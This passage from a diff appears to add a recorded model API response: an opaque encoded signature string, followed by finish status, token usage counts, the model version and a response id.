Yn/wRnmRR3P6ZC9pVlIZxCg9bbkzQ/xtlaCRLGGTJ7tB2rzFmiewOuX5qvexWtA8s+LHAB8FNYNwEbSxIYBlHntRv2S/S4/zs630AUgoT6QC0PNpJYa4kK4v6rl4Hd/OVsJ7XpLCAnO3gmenwlHZJ8AO9cfePwZB9GZDXHNzh0gaVzgq5MbWjWZeKGa12bP0dKLCTMGnB8o7B4itytzp57k8Goq7BYY5eGMiUUQyRaaOTRGZNWg0VG23jtSus1Q7XDaZPthAqfPGP7nxfkLDyAvgD3gcBdhT522fvZ21P49CIx4uTd+8V02CyzoK7fdNpXsgWY5eVzFk8eTg8318g+kAvi8hkqvBKRdM8iNBpdak3gRvFr6ghO+fOt2b/vlFCDO72JqXartx40be27oHJIKXwpeoYBrqay45U9aLza44/xtkNws4sjwCZjO7yHtBe0AYZksheMd8YxtBar6drN63IsZaBeRP9ULx+pwXdFy9MGqylpygvolQ5Z9kPYKFtbJVJK9Xt+Mduknq1n1IQNGUwwG73L0eWtn+NAFYnnHiMBdaHqW1U9E/h2/XA1x37YlRqwtPSp46oBa/kczV32QsrMOq7ry4Hs7GmqCBs9sr7uLE2NP7MqSuGmt+5+HH8yXaQstlKLXwBZ53hiHzInaaX0h9VDOgGez/tNEWu0KxIusFJsc7G+E0gsMwN7U91MZc2+c4nHp57/GZ11aLA4kXUe5OW+iu9XeVtqwjOM8V1eoizxtYJPgq1+RzxuC0IzZcVBT8Z5TIHx2tCREzbIOd9rrs++XnMl1pKovQ1F8wXHpJiEe24hP5bTgADtbZnULvpaGAeqZETFN90rlukCji2axPNcS8LWdHxr1BrHCLfZMrt6eRwguL1uKwa2XrvUpit7IdemErnSTevmHk8d5WFmH3WT+GPXGIgWfimx+1DEn4sA7z5dXoeBIUEh4Wg8FmppWWL5bKbxSWqPwl+OUIjdbz8qQImAjNgWCm4nPpjfbyjhPWCr/MqVL6gYDFtEm8Ujlo49nlIEF/v4Ge+1uVsIlO+GpM0IC0V7JAV2lYdYKb7staOaWynW/gnQbwr6pds1CwXBpnvhIUaaf2yxPr/J9L9xNCiGLyxVUglcvecsu+YGphKDwgc9gvx4htiXPjwkS18GIW1zHF0VTcIdBbhL0C+6vjPCU5+Bd89io+j84lcV+/RrhhvZZK/B60VM9JqsLovt7wft3/Kf/CrqGdXvwAbVCGv3rjNbDIZiXsEMvL5eTuN0iS5ZpERf0V7FixpcCjyIBjQh74lGX/EAz4RICYssaw2miKO4ULKd8VkffkuqNHeUQsktwYbryIHLWtq/PLhVk9YCkqzfTIlVCz4BTGWvZPdsKKVTDJ3MdfYN89gnUiOPgPtfw6aY5E12aT/nuyXnFIt4JSu8kirJqOpXdzGpPuqmD76ryFe3qKtRxOt0nISsQLUBa95VUDsFqvUspI0JWAS9wrnGlv25dyXxkPmtAmr1/CctnU9jiV+oRUAKVNI0ez2o4fpRIOmU8RjCOET/Jxbtg35ZqPy4sWsjevtnioH+I7RC4I4pWkEEG4SfjL7sGZCE1yXKY5ajlLSsPcanJHK0Oj4R8eXi7vmoihuvypXExJA+K0cynNG2/BES2jGiORCAS6HxY0h7M93uXnKyIJpMVLqccCeYYohuPPCJnms9OdXudowalhaiSaW1+zI8DdQkOJodosvct1kk/AYpwVOQWN/AvEEp2OxaDrDmiBRHG+N/ijADHkkWifevyGeX6kTYtzuRAndNxFr7iWQ/wdmEy"
+      }
+     ],
+     "role": "model"
+    },
+    "finishReason": "STOP",
+    "index": 0,
+    "finishMessage": "Model generated function call(s)."
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 18862,
+   "candidatesTokenCount": 731,
+   "totalTokenCount": 22695,
+   "promptTokensDetails": [
+    {
+     "modality": "TEXT",
+     "tokenCount": 18862
+    }
+   ],
+   "thoughtsTokenCount": 3102,
+   "serviceTier": "standard"
+  },
+  "modelVersion": "gemini-3.5-flash-lite",
+  "responseId": "o1QUa_GWK5WwvdIP18re8AM"
+ }
+}
